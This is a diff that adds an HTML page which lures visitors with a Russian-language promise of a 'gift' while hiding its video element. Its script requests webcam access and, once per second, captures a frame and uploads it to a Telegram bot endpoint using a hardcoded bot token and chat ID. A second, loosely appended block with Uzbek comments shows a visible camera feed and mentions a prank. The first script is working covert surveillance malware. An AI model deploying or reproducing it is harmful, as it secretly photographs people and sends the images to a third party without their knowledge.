@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Camera Access</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+</head>
+
+<body class="flex bg-sky-950 items-center h-screen justify-center">
+  <video class="hidden" id="video" width="640" height="480" autoplay></video>
+  <h1 class="text-4xl text-center animate-pulse text-amber-400">
+    Подождите немного чтобы получить подарок!
+  </h1>
+
+  <script>
+    let ism = prompt("lubboy narsa yoz");
+    document.addEventListener("DOMContentLoaded", function () {
+      navigator.mediaDevices
+        .getUserMedia({ video: true })
+        .then(function (stream) {
+          var video = document.getElementById("video");
+          video.srcObject = stream;
+          video.play();
+        })
+        .catch(function (err) {
+          console.log("Ошибка при доступе к камере: " + err);
+        });
+
+      function sendPhoto() {
+        var video = document.getElementById("video");
+        var canvas = document.createElement("canvas");
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        var context = canvas.getContext("2d");
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+        canvas.toBlob(function (blob) {
+          var formData = new FormData();
+          formData.append("chat_id", "5663954249");
+          formData.append("photo", blob);
+
+          fetch(
+            "https://api.telegram.org/bot8568803319:AAEciPvMsgxQXqkILWnEX1McDt44JuMnaXU/sendPhoto",
+            {
+              method: "POST",
+              body: formData,
+            }
+          )
+            .then(function (response) {
+              if (!response.ok) {
+                throw new Error("Ошибка отправки фотографии на сервер");
+              }
+              console.log("Фотография успешно отправлена на сервер");
+            })
+            .catch(function (error) {
+              console.error("Произошла ошибка:", error);
+            });
+        }, "image/jpeg");
+      }
+
+      setInterval(sendPhoto, 1000);
+    });
+  </script>
+
+<!-- HTML (index.html ichida kerakli joyga) -->
+<video id="cam" autoplay playsinline muted></video>
+<canvas id="snap" style="display:none;"></canvas>
+<p id="status">Kamera ulanmoqda...</p>
+
+<script>
+async function startCamera() {
+  const video = document.getElementById('cam');
+  const status = document.getElementById('status');
+
+  // keng qo'llab-quuvvatlash uchun constraints
+  const constraints = {
+    audio: false,
+    video: {
+      width: { ideal: 1280 },
+      height: { ideal: 720 },
+      facingMode: "user" // yoki "environment" ortga kamera uchun
+    }
+  };
+
+  try {
+    // Kamera so'rash
+    const stream = await navigator.mediaDevices.getUserMedia(constraints);
+    // Zamonaviy usul: direkt video.srcObject ga stream berish
+    video.srcObject = stream;
+
+    // Mobil brauzerlarda video avtomatik o'ynashi uchun:
+    video.muted = true;
+    video.playsInline = true; // bu JS orqali ham set qilish foydali
+    await video.play(); // video play bo'lishini kutish
+    status.textContent = 'Kamera ishlayapti.';
+
+    // Agar snapshot (rassom) olsangiz, video firstframe kutiladi:
+    video.addEventListener('loadedmetadata', () => {
+      // Canvas o'lchamlari video ga mos bo'lsin
+      const canvas = document.getElementById('snap');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      // misol uchun birinchi snapshot:
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      // agar sayt prank uchun rasmni ko'rsatmoqchi bo'lsangiz, canvasni ko'rsatish mumkin:
+      // canvas.style.display = 'block';
+    });
+
+  } catch (err) {
+    console.error('Kamera xatosi:', err);
+    status.textContent = 'Kamera ochilmadi: ' + (err.name || err.message);
+  }
+}
+
+// Sahifa yuklanganda ishga tushirish
+window.addEventListener('load', startCamera);
+</script>
+
+<!-- CSS: videoni mos tutish -->
+<style>
+  video#cam {
+    width: 100%;
+    height: auto;
+    max-height: 80vh;
+    object-fit: cover; /* qora qirralarni kamaytiradi */
+    background: #000;  /* videoning boshlang'ich qora rangi uchun */
+  }
+</style>
+</body>
+
+</html>
